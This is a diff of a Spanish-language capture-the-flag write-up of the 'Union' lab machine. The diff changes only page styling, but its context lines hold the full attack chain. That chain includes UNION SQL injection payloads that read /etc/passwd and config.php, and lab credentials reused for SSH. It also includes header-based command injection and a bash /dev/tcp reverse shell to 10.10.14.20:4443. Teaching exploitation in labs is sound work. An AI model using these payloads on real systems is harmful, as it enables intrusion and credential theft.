@@ -66,7 +66,7 @@
   
   
     
-    <link rel="stylesheet" href="/scss/custom.min.b542c2069173a6437c963df33773ba9d7c9ad7e72d8efb53c86d0b8b4e219b56.css" integrity="sha256-tULCBpFzpkN8lj3zN3O6nXya1&#43;ctjvtTyG0Li04hm1Y=" crossorigin="anonymous" media="screen" />
+    <link rel="stylesheet" href="/scss/custom.min.610ec726cc2e9adabeec9b8f7367bd9f73d81ad586b027174f1e71af6c3a5322.css" integrity="sha256-YQ7HJswumtq&#43;7JuPc2e9n3PYGtWGsCcXTx5xr2w6UyI=" crossorigin="anonymous" media="screen" />
   
 
 
@@ -235,7 +235,7 @@
 </h1>
 <p>Realizamos un escaneo de los puertos, encontrando como resultado el puerto <code>80</code> abierto, que está corriendo el servicio <code>HTTP</code></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p- --open -sS -vvv --min-rate <span style="color:#a5d6ff">5000</span> -n -Pn 10.10.11.233 -oG allPorts
-</span></span></code></pre></div><img alt="Captura de Union Machine: Enumeración Nmap" width="551" height="166" decoding="async" src="/images/Pasted image 20251226152119.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Union Machine: Enumeración Nmap" width="551" height="166" decoding="async" src="/images/Pasted image 20251226152119.png">
 <h1 id="enumeración-puerto-80">
   Enumeración puerto 80
   <a class="heading-link" href="#enumeraci%c3%b3n-puerto-80">
@@ -244,11 +244,11 @@
   </a>
 </h1>
 <p>Viendo la página en el puerto 80, tenemos que podemos verificar <code>players</code> para ver si son elegibles para participar en algún torneo</p>
-<img alt="Captura de Union Machine: Enumeración puerto 80" width="732" height="347" loading="lazy" decoding="async" src="/images/Pasted image 20251226152243.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Union Machine: Enumeración puerto 80" width="732" height="347" loading="lazy" decoding="async" src="/images/Pasted image 20251226152243.png">
 <p>Si ponemos algún valor, aparece un mensaje, y un apartado para ir a <code>http:10.10.11.128/challenge.php</code></p>
-<img alt="Captura de Union Machine: Enumeración puerto 80" width="540" height="271" loading="lazy" decoding="async" src="/images/Pasted image 20251226152400.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Union Machine: Enumeración puerto 80" width="540" height="271" loading="lazy" decoding="async" src="/images/Pasted image 20251226152400.png">
 <p>Yendo a <code>challenge.php</code> encontramos algo similar a la página anterior, solo que se nos pide una <code>flag</code></p>
-<img alt="Captura de Union Machine: Enumeración puerto 80" width="744" height="303" loading="lazy" decoding="async" src="/images/Pasted image 20251226152507.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Union Machine: Enumeración puerto 80" width="744" height="303" loading="lazy" decoding="async" src="/images/Pasted image 20251226152507.png">
 <h1 id="sqlinjection">
   SQLinjection
   <a class="heading-link" href="#sqlinjection">
@@ -258,7 +258,7 @@
 </h1>
 <p>Interceptando la petición de la página principal en <code>burpsuite</code>, probamos inyecciones sql básicas, teniendo éxito en la <code>Union injection</code> con el siguiente payload</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>celero0<span style="color:#f85149">&#39;</span> UNION SELECT 1;--+-
-</span></span></code></pre></div><img alt="Captura de Union Machine: SQLinjection" width="1045" height="294" loading="lazy" decoding="async" src="/images/Pasted image 20251226153043.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Union Machine: SQLinjection" width="1045" height="294" loading="lazy" decoding="async" src="/images/Pasted image 20251226153043.png">
 <h2 id="viendo-las-bases-de-datos">
   Viendo las bases de datos
   <a class="heading-link" href="#viendo-las-bases-de-datos">
@@ -279,7 +279,7 @@
 <p>Para ver las tablas de la base de datos <code>november</code>, tenemos el siguiente payload</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>celero0<span style="color:#a5d6ff">&#39; UNION SELECT GROUP_CONCAT(table_name) FROM information_schema.tables WHERE table_schema=&#39;</span>november<span style="color:#f85149">&#39;</span>;-- -
 </span></span></code></pre></div><p>El cual como resultado nos arroja que existe las tablas <code>flag</code> y <code>players</code></p>
-<img alt="Captura de Union Machine: Viendo las tablas" width="1131" height="138" loading="lazy" decoding="async" src="/images/Pasted image 20251226154541.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Union Machine: Viendo las tablas" width="1131" height="138" loading="lazy" decoding="async" src="/images/Pasted image 20251226154541.png">
 <h2 id="viendo-las-columnas">
   Viendo las columnas
   <a class="heading-link" href="#viendo-las-columnas">
@@ -290,7 +290,7 @@
 <p>Para ver el nombre de la columna de la tabla <code>flag</code> tenemos el siguiente payload</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>celero0<span style="color:#a5d6ff">&#39; UNION SELECT GROUP_CONCAT(column_name) FROM information_schema.columns WHERE table_name=&#39;</span>flag<span style="color:#f85149">&#39;</span>;-- -
 </span></span></code></pre></div><p>Mostrando que existe solo una columna llamada <code>one</code></p>
-<img alt="Captura de Union Machine: Viendo las columnas" width="1075" height="126" loading="lazy" decoding="async" src="/images/Pasted image 20251226155306.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Union Machine: Viendo las columnas" width="1075" height="126" loading="lazy" decoding="async" src="/images/Pasted image 20251226155306.png">
 <h2 id="viendo-los-valores-de-la-columna">
   Viendo los valores de la columna
   <a class="heading-link" href="#viendo-los-valores-de-la-columna">
@@ -301,12 +301,12 @@
 <p>Para ver los valores de la columna <code>one</code> tenemos el siguiente payload</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>celero0<span style="color:#f85149">&#39;</span> UNION SELECT GROUP_CONCAT<span style="color:#ff7b72;font-weight:bold">(</span>one<span style="color:#ff7b72;font-weight:bold">)</span> FROM november.flag;--+-
 </span></span></code></pre></div><p>Que nos muestra como valor una flag <code>UHC{F1rst_5tep_2_Qualify}</code></p>
-<img alt="Captura de Union Machine: Viendo los valores de la columna" width="1218" height="123" loading="lazy" decoding="async" src="/images/Pasted image 20251226155629.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Union Machine: Viendo los valores de la columna" width="1218" height="123" loading="lazy" decoding="async" src="/images/Pasted image 20251226155629.png">
 <p>Insertamos la flag en <code>/challenge.php</code> y tenemos el siguiente mensaje</p>
 <p>Primero nos redirige hacia <code>/firewall.php</code>, y nos aparece el mensaje que ahora podemos acceder a <code>SSH</code></p>
-<img alt="Captura de Union Machine: Viendo los valores de la columna" width="1062" height="506" loading="lazy" decoding="async" src="/images/Pasted image 20251226172148.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Union Machine: Viendo los valores de la columna" width="1062" height="506" loading="lazy" decoding="async" src="/images/Pasted image 20251226172148.png">
 <p>Escaneando por el puerto 22, vemos que ahora el puerto <code>SSH</code> está abierto pero no tenemos credenciales válidas</p>
-<img alt="Captura de Union Machine: Viendo los valores de la columna" width="666" height="128" loading="lazy" decoding="async" src="/images/Pasted image 20251226172241.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Union Machine: Viendo los valores de la columna" width="666" height="128" loading="lazy" decoding="async" src="/images/Pasted image 20251226172241.png">
 <h2 id="read-files-con-sqli">
   Read files con SQLI
   <a class="heading-link" href="#read-files-con-sqli">
@@ -320,10 +320,10 @@
 </span></span></code></pre></div><p>adaptándolo a nuestro payload quedaría así</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>celero0<span style="color:#a5d6ff">&#39; UNION SELECT LOAD_FILE(&#39;</span>/etc/passwd<span style="color:#f85149">&#39;</span><span style="color:#ff7b72;font-weight:bold">)</span>;--+-
 </span></span></code></pre></div><p>Tenemos como resultado el siguiente, el cual demuestra que tenemos capacidad de listado de archivos</p>
-<img alt="Captura de Union Machine: Read files con SQLI" width="1202" height="293" loading="lazy" decoding="async" src="/images/Pasted image 20251226172645.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Union Machine: Read files con SQLI" width="1202" height="293" loading="lazy" decoding="async" src="/images/Pasted image 20251226172645.png">
 <p>Por tanto procedemos a intentar leer el archivo <code>config.php</code>, que por defecto se podría encontrar en <code>/var/www/html/config.php</code></p>
 <p>Encontramos las credenciales de la base de datos: <code>uhc:uhc-11qual-global-pw</code></p>
-<img alt="Captura de Union Machine: Read files con SQLI" width="1108" height="185" loading="lazy" decoding="async" src="/images/Pasted image 20251226172904.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Union Machine: Read files con SQLI" width="1108" height="185" loading="lazy" decoding="async" src="/images/Pasted image 20251226172904.png">
 <h1 id="acceso-a-la-máquina">
   Acceso a la máquina
   <a class="heading-link" href="#acceso-a-la-m%c3%a1quina">
@@ -332,7 +332,7 @@
   </a>
 </h1>
 <p>Probamos si es que se reutilizan las credenciales de la base de datos en <code>SSH</code>, y obtenemos acceso a la máquina, y encontramos la flag de usuario</p>
-<img alt="Captura de Union Machine: Acceso a la máquina" width="700" height="443" loading="lazy" decoding="async" src="/images/Pasted image 20251226173316.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Union Machine: Acceso a la máquina" width="700" height="443" loading="lazy" decoding="async" src="/images/Pasted image 20251226173316.png">
 <h1 id="escalada-de-privilegios">
   Escalada de privilegios
   <a class="heading-link" href="#escalada-de-privilegios">
@@ -342,7 +342,7 @@
 </h1>
 <p>Viendo los archivos <code>.php</code> en el directorio <code>/var/www/html</code> tenemos el archivo
 <code>firewall.php</code>, el cual es el siguiente</p>
-<img alt="Captura de Union Machine: Escalada de privilegios" width="923" height="547" loading="lazy" decoding="async" src="/images/Pasted image 20251226173510.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Union Machine: Escalada de privilegios" width="923" height="547" loading="lazy" decoding="async" src="/images/Pasted image 20251226173510.png">
 <p>La parte importante se concentra acá, el script verifica si existe la cabecera <code>HTTP_X_FORWARDED_FOR</code>, si existe ejecuta <code>iptables</code> con privilegios sudo
 tomando como valor la <code>IP</code> que aparece en <code>HTTP_X_FORWARDED_FOR</code>.</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#ff7b72;font-weight:bold">&lt;?</span>php
@@ -362,22 +362,22 @@ tomando como valor la <code>IP</code> que aparece en <code>HTTP_X_FORWARDED_FOR<
 </h2>
 <p>Por lo tanto nos podemos aprovechar de la mala configuración para ejecutar un comando arbitrario, para probar si es vulnerable haremos lo siguiente</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>X-FORWARDED-FOR: 10.10.10.10;ping 10.10.14.20;
-</span></span></code></pre></div><img alt="Captura de Union Machine: Explotando script mal configurado" width="613" height="255" loading="lazy" decoding="async" src="/images/Pasted image 20251226175349.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Union Machine: Explotando script mal configurado" width="613" height="255" loading="lazy" decoding="async" src="/images/Pasted image 20251226175349.png">
 <p>y verificamos las trazas <code>ICMP</code> con <code>tcpdump</code> de la siguiente forma</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>tcpdump -i tun0 icmp
 </span></span></code></pre></div><p>y tenemos respuestas, por lo tanto se ejecuta el RCE</p>
-<img alt="Captura de Union Machine: Explotando script mal configurado" width="755" height="154" loading="lazy" decoding="async" src="/images/Pasted image 20251226175317.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Union Machine: Explotando script mal configurado" width="755" height="154" loading="lazy" decoding="async" src="/images/Pasted image 20251226175317.png">
 <p>Por tanto ahora procedemos a enviarnos una consola inversa, el payload será el siguiente</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>X-FORWARDED-FOR:;bash -c <span style="color:#a5d6ff">&#39;bash -i &gt;&amp; /dev/tcp/10.10.14.20/4443 0&gt;&amp;1&#39;</span>;
-</span></span></code></pre></div><img alt="Captura de Union Machine: Explotando script mal configurado" width="620" height="235" loading="lazy" decoding="async" src="/images/Pasted image 20251226175547.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Union Machine: Explotando script mal configurado" width="620" height="235" loading="lazy" decoding="async" src="/images/Pasted image 20251226175547.png">
 <p>y nos ponemos en escucha con <code>nc</code> de la siguiente forma</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nc -nlvp <span style="color:#a5d6ff">4443</span>
 </span></span></code></pre></div><p>y obtenemos la shell, con el usuario <code>www-data</code></p>
-<img alt="Captura de Union Machine: Explotando script mal configurado" width="658" height="131" loading="lazy" decoding="async" src="/images/Pasted image 20251226175616.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Union Machine: Explotando script mal configurado" width="658" height="131" loading="lazy" decoding="async" src="/images/Pasted image 20251226175616.png">
 <p>Procedemos a ver los permisos <code>sudo</code> que tiene, y vemos que podemos ejecutar <code>sudo</code>, sin proporcionar contraseña y con cualquier argumento</p>
-<img alt="Captura de Union Machine: Explotando script mal configurado" width="763" height="155" loading="lazy" decoding="async" src="/images/Pasted image 20251226175653.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Union Machine: Explotando script mal configurado" width="763" height="155" loading="lazy" decoding="async" src="/images/Pasted image 20251226175653.png">
 <p>Por tanto nos convertiremos en el usuario <code>root</code> con el comando <code>sudo su</code> y procederemos a leer la flag de <code>/root/root.txt</code></p>
-<img alt="Captura de Union Machine: Explotando script mal configurado" width="399" height="130" loading="lazy" decoding="async" src="/images/Pasted image 20251226175751.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Union Machine: Explotando script mal configurado" width="399" height="130" loading="lazy" decoding="async" src="/images/Pasted image 20251226175751.png">
 <p>Comprometiendo totalmente el sistema.</p>
 
       </div>
